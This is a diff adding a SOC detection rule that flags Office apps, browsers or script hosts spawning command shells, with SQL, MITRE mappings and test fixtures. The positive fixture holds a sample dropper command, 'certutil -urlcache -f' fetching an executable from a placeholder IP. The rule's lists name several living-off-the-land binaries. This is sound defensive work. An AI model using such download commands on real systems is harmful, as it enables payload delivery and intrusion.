@@ -1,0 +1,76 @@
+name: office_spawns_shell
+title: "Office / browser spawning a command shell"
+hypothesis: |
+  A productivity app (Word, Excel, Outlook, a browser, mshta, wscript)
+  spawning cmd/powershell/sh is the canonical macro/exploit → execution
+  hand-off. Almost never legitimate on an endpoint.
+
+  Matched on the parent/child PAIR, which is the only way to say it. The
+  previous form searched `rule_description` for an office name followed by a
+  shell name, and that field is one process's `image + " " + cmd_line` — a
+  real child event reads "C:\…\cmd.exe /c …" and never contains "winword",
+  so the pattern could not match a genuine spawn on any path. It matched
+  only the fixture, which had been written in the same shape.
+mitre_tactics:    ["TA0002"]
+mitre_techniques: ["T1059", "T1204.002"]
+playbook:         endpoint
+schedule:         "0 */2 * * *"
+tenants:          ["all"]
+lookback_days:    3
+sql: |
+  SELECT
+    hostname,
+    argMax(user_name, time) AS actor,
+    user_key,
+    min(user_key_basis) AS user_key_basis,
+    replaceRegexpOne(lowerUTF8(coalesce(nullIf(parent_process_name, ''), nullIf(JSONExtractString(raw, 'parent_process_name'), ''), nullIf(JSONExtractString(raw, 'ParentImage'), ''), '')), '^.*[\/]', '') AS parent,
+    lowerUTF8(coalesce(nullIf(process_name, ''), nullIf(JSONExtractString(raw, 'process_name'), ''), '')) AS child,
+    any(coalesce(nullIf(cmd_line, ''), nullIf(JSONExtractString(raw, 'cmd_line'), ''), rule_description)) AS cmd_line,
+    count()   AS hits,
+    {{ provenance }},
+    min(time) AS first_seen,
+    max(time) AS last_seen
+  FROM soc.events_all
+  WHERE tenant_id = '{{ tenant_id }}'
+    AND {{ window }}
+    AND class_uid = 1007
+    AND replaceRegexpOne(lowerUTF8(coalesce(nullIf(parent_process_name, ''), nullIf(JSONExtractString(raw, 'parent_process_name'), ''), nullIf(JSONExtractString(raw, 'ParentImage'), ''), '')), '^.*[\/]', '') IN ('winword.exe','excel.exe','powerpnt.exe','outlook.exe','onenote.exe',
+                   'msaccess.exe','visio.exe','mshta.exe','wscript.exe','cscript.exe',
+                   'acrord32.exe','acrobat.exe','chrome.exe','msedge.exe','firefox.exe','mspub.exe','eqnedt32.exe')
+    AND lowerUTF8(coalesce(nullIf(process_name, ''), nullIf(JSONExtractString(raw, 'process_name'), ''), '')) IN ('cmd.exe','powershell.exe','pwsh.exe','wscript.exe','cscript.exe',
+                  'mshta.exe','rundll32.exe','regsvr32.exe','certutil.exe','bitsadmin.exe',
+                  'bash','sh','dash','python.exe','python3','perl')
+  GROUP BY hostname, user_key, ifNull(user_key, user_name), parent, child
+  HAVING hits >= 1
+severity_expr: "5"
+iris:
+  case_title: "Office→shell — {{ hostname }}/{{ actor }} ({{ tenant_id }})"
+  classification: "Execution"
+fixtures:
+  positive:
+    why: "Word spawning cmd — the macro-execution shape, in the field layout the gateway emits"
+    event:
+      class_uid: 1007
+      process_name: cmd.exe
+      parent_process_name: winword.exe
+      cmd_line: "cmd.exe /c certutil -urlcache -f http://198.51.100.9/a.exe"
+      rule_description: "C:\\Windows\\System32\\cmd.exe /c certutil -urlcache -f http://198.51.100.9/a.exe"
+  negative:
+    - why: "Office on its own; no child shell"
+      event:
+        class_uid: 1007
+        process_name: winword.exe
+        parent_process_name: explorer.exe
+        rule_description: "C:\\Program Files\\Microsoft Office\\winword.exe C:\\Users\\jane\\report.docx"
+    - why: "a shell with an ordinary parent — the pairing is what matters, not either half"
+      event:
+        class_uid: 1007
+        process_name: cmd.exe
+        parent_process_name: explorer.exe
+        rule_description: "C:\\Windows\\System32\\cmd.exe /c ipconfig /all"
+    - why: "an office parent spawning its own updater, not a shell"
+      event:
+        class_uid: 1007
+        process_name: officeclicktorun.exe
+        parent_process_name: winword.exe
+        rule_description: "C:\\Program Files\\Common Files\\OfficeClickToRun.exe /update"
